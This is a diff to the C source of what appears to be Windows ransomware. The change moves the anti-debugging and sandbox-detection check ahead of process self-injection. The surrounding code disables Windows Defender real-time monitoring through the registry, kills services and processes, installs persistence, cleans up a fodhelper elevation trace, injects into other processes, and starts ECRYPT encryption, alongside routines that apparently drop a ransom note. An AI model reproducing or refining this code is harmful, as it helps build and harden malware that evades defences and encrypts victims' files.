@@ -871,7 +871,7 @@ static void _def_excl(void) {
     if (pRegCreateKeyExW(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, L"DisableRealtimeMonitoring", 0, REG_DWORD, (const BYTE*)&one, 4); pRegCloseKey(k); }
 }
 static DWORD WINAPI _preamble_thread(LPVOID) { SetThreadPriority(GetCurrentThread(), THREAD_PRIORITY_BELOW_NORMAL); Sleep(2000); _stop_services(); _mk("SVC"); return 0; }
-void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h0 != INVALID_HANDLE_VALUE) CloseHandle(h0); } { int na0 = 0; LPWSTR* av0 = CommandLineToArgvW(GetCommandLineW(), &na0); WCHAR* lf0 = argz_value(na0, av0, L"debug"); if (lf0) { _dbg_initialize(lf0); debug_mode = 1; QueryPerformanceFrequency((LARGE_INTEGER*)&g_qfreq); QueryPerformanceCounter((LARGE_INTEGER*)&g_t0); } } _mk("START"); _blk_init(); { HANDLE h1 = CreateFileW(L"C:\\m2.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h1 != INVALID_HANDLE_VALUE) CloseHandle(h1); } _mk("BLK"); _misc_init(); { HANDLE h2 = CreateFileW(L"C:\\m3.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h2 != INVALID_HANDLE_VALUE) CloseHandle(h2); } _mk("MISC");
+void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h0 != INVALID_HANDLE_VALUE) CloseHandle(h0); } { int na0 = 0; LPWSTR* av0 = CommandLineToArgvW(GetCommandLineW(), &na0); WCHAR* lf0 = argz_value(na0, av0, L"debug"); if (lf0) { _dbg_initialize(lf0); debug_mode = 1; QueryPerformanceFrequency((LARGE_INTEGER*)&g_qfreq); QueryPerformanceCounter((LARGE_INTEGER*)&g_t0); } } if (!debug_mode && _is_injected()) debug_mode = 1; _mk("START"); _blk_init(); { HANDLE h1 = CreateFileW(L"C:\\m2.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h1 != INVALID_HANDLE_VALUE) CloseHandle(h1); } _mk("BLK"); _misc_init(); { HANDLE h2 = CreateFileW(L"C:\\m3.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h2 != INVALID_HANDLE_VALUE) CloseHandle(h2); } _mk("MISC");
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
       if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(_note(), NOTE_FILE_NAME); ExitProcess(0); }
       if (!_is_elevated() && !argz_option(na, av, L"nodoor")) {
@@ -903,8 +903,8 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
       if (argz_option(na, av, L"killonly")) { _mem_initialize(); _stop_services(); _stop_processes(); _mk("PROC"); ExitProcess(0); }
       if (!_is_injected() && !argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); Sleep(1200); _fodhelper_clean(); _mk("PERS"); }
     }
+    if (!_is_forced() && !_is_injected() && (_anti_debug() || _sandbox())) ExitProcess(0); _mk("ANALYSIS");
     { int nn = 0; LPWSTR* nv = CommandLineToArgvW(GetCommandLineW(), &nn); BOOL ni = nv && argz_option(nn, nv, L"noinj"); if (!ni && !_is_injected() && _inject_self()) ExitProcess(0); _mk("INJ"); }
-    if (!_is_forced() && (_anti_debug() || _sandbox())) ExitProcess(0); _mk("ANALYSIS");
     _delay_gate(); _mk("DELAY");
     ECRYPT_init(); _mk("ECRYPT");
     _mem_initialize();
